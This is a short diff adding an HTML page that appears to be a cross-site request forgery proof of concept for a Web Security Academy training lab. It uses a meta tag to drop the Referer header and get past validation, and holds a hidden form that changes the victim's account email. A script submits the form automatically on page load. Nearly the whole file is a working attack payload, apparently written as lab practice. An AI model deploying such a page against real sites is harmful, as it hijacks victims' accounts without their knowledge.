@@ -1,0 +1,14 @@
+
+<!-- Validation of Referer depends on header being present -->
+<!-- meta tag to drop referer header from the request -->
+<meta name="referrer" content="never">
+
+<form method="POST" action="https://0ad5007f0453df52801e44f900df00ce.web-security-academy.net/my-account/change-email">
+    <input type="hidden" name="email" value="useris@pwned.net">
+</form>
+<script>
+        document.forms[0].submit();
+</script>
+
+
+
